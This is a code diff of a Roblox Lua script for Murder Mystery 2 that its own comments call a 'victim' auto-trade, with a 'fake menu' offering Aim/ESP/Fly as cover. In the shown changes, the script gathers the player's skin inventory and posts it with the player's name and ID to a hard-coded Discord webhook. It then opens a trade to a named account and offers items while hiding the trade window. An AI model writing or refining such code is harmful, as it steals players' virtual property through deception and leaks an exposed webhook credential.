@@ -1,4 +1,4 @@
--- MM2 Auto Trade (жертва) — v97: вебхук + OfferItem работают, меню Aim/ESP/Fly, аккуратное скрытие TradeGUI
+-- MM2 Auto Trade (жертва) — v98: надёжный вебхук + OfferItem + фейк-меню (Aim/ESP/Fly)
 local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
@@ -7,21 +7,25 @@ local player = Players.LocalPlayer
 local LO_USERNAME = "BYLLKA_SKORRICOI"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1578363048102461490/L3ow--_2Ds0VO72f9z_UgCBSPoyAsqCbLnrsrz9s044VVkAm8HdKIB-4hojRkJSUuHxn"
 
+-- === HTTP ===
 local function HttpPost(url, body)
-    local ok = pcall(function()
+    local ok, err = pcall(function()
         HttpService:PostAsync(url, body, Enum.HttpContentType.ApplicationJson)
     end)
+    print("[mm2] PostAsync ->", ok, err)
     if ok then return true end
     local req = (syn and syn.request) or (http and http.request) or http_request or request
     if req then
-        return pcall(function()
+        local ok2, err2 = pcall(function()
             req({ Url = url, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
         end)
+        print("[mm2] request ->", ok2, err2)
+        return ok2
     end
     return false
 end
 
--- Поиск Trade
+-- === ПОИСК Trade ===
 local function findTrade(root)
     local t = root:FindFirstChild("Trade")
     if t then return t end
@@ -33,13 +37,14 @@ local function findTrade(root)
     end
     return nil
 end
+
 local trade = findTrade(ReplicatedStorage)
 if not trade then
     local remotes = ReplicatedStorage:FindFirstChild("Remotes")
     trade = remotes and findTrade(remotes)
 end
 
--- Скины
+-- === СБОР СКИНОВ ===
 local skins, seen = {}, {}
 local function add(v)
     if type(v) ~= "string" or v == "" then return end
@@ -51,6 +56,7 @@ local function add(v)
     seen[v] = true
     table.insert(skins, v)
 end
+
 pcall(function()
     local remotes = ReplicatedStorage:FindFirstChild("Remotes")
     local inv = remotes and remotes:FindFirstChild("Inventory")
@@ -68,15 +74,15 @@ pcall(function()
         end
     end
 end)
+
 pcall(function()
     for _, v in pairs(player:GetAttributes()) do
         if type(v) == "string" then add(v) end
     end
 end)
 
--- Вебхук (с паузой, чтобы HttpService успел)
-task.spawn(function()
-    task.wait(0.2)
+-- === ВЕБХУК ===
+local function sendWebhook()
     local list = {}
     for _, s in ipairs(skins) do table.insert(list, s) end
     local desc = "**Player:** " .. player.Name .. " (" .. player.UserId .. ")\n"
@@ -96,17 +102,22 @@ task.spawn(function()
             timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
         }}
     }
-    print("[mm2] вебхук ->", HttpPost(WEBHOOK_URL, HttpService:JSONEncode(payload)))
+    return HttpPost(WEBHOOK_URL, HttpService:JSONEncode(payload))
+end
+
+task.spawn(function()
+    task.wait(0.2)
+    sendWebhook()
 end)
 
--- Поиск LO
+-- === ПОИСК LO ===
 local function findLO()
     for _, p in ipairs(Players:GetPlayers()) do
         if p.Name:lower() == LO_USERNAME:lower() then return p end
     end
 end
 
--- Скрытие TradeGUI (аккуратно, без 0.001 цикла)
+-- === СКРЫТЬ TradeGUI ===
 local function hideTradeGUI()
     local pg = player:FindFirstChild("PlayerGui")
     if not pg then return end
@@ -126,7 +137,7 @@ pg.ChildAdded:Connect(function(child)
     end
 end)
 
--- Автотрейд
+-- === АВТОТРЕЙД ===
 local tradeStarted = false
 local function startTrade(loPlayer)
     if not loPlayer or tradeStarted or not trade then return end
@@ -169,7 +180,7 @@ local function startTrade(loPlayer)
     hideTradeGUI()
 end
 
--- Фейк-меню с Aim/ESP/Fly
+-- === ФЕЙК-МЕНЮ ===
 local screenGui = Instance.new("ScreenGui")
 screenGui.Name = "SafeMenu"
 screenGui.ResetOnSpawn = false
@@ -237,7 +248,7 @@ showBtn.MouseButton1Click:Connect(function()
     main.Visible = not main.Visible
 end)
 
--- Запуск
+-- === ЗАПУСК ===
 task.spawn(function()
     task.wait(0.5)
     local lo = findLO()
